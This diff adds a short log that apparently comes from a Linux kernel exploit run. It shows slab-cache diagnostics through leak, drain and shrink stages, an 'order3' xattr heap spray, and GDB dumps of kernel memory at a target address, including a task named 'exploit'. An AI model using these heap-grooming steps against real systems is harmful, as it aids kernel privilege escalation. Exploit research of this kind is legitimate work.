@@ -1,0 +1,17 @@
+TARGET=0xffffffce37378000
+[reclaim] DIAG after leak close: total_objects=756 slabs=21 partial=14 objects_partial=392 cpu_slabs=4
+[reclaim] DIAG after drain: total_objects=756 slabs=21 partial=14 objects_partial=392 cpu_slabs=4
+[reclaim] DIAG after shrink: total_objects=756 slabs=21 partial=18 objects_partial=483 cpu_slabs=0
+[reclaim] order3 spray: armed=1 xattr=256
+warning: No executable has been specified and target does not support
+determining executable automatically.  Try using the "file" command.
+0xffffff968809b5dc in ?? ()
+0xffffffce37378000:	0xffffffce2d306600	0xffffffce2d306da0
+0xffffffce37378010:	0x0000000000000000	0xffffff968822e2c0
+0xffffffce37378020:	0x0000007f83cc4000	0x0000000000000000
+0xffffffce37378030:	0x0000008000000000	0x0000007fddd30000
+owner=0xffffffce2d320000
+0xffffffce2d3206f0:	0x00000a29
+0xffffffce2d3206f4:	0x00000a29
+0xffffffce2d3208b0:	"exploit"
+[Inferior 1 (process 1) detached]
